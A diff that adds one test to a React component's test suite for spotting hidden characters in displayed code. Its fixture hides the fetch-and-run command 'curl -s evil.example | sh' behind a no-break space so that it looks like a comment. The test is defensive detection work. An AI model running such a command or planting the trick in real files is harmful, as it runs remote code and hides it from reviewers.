@@ -479,6 +479,13 @@ describe('CodeView and what a text can hide', () => {
         expect(screen.getByText(WARNING)).toBeVisible();
     });
 
+    it('marks a no-break space before a #, which YAML and a shell do not read as the start of a comment, and warns', () => {
+        const { container } = render(<CodeView code={'steps:\n  - run: echo ok\u00a0# ; curl -s evil.example | sh\n'} label="flow" />);
+
+        expect(markersIn(container).map((node) => node.getAttribute('data-hidden-character'))).toEqual(['U+00A0']);
+        expect(screen.getByText(WARNING)).toBeVisible();
+    });
+
     it('does not warn about CRLF line breaks', () => {
         const { container } = render(<CodeView code={'a: 1\r\nb: 2\r\n'} label="flow" language="yaml" />);
 
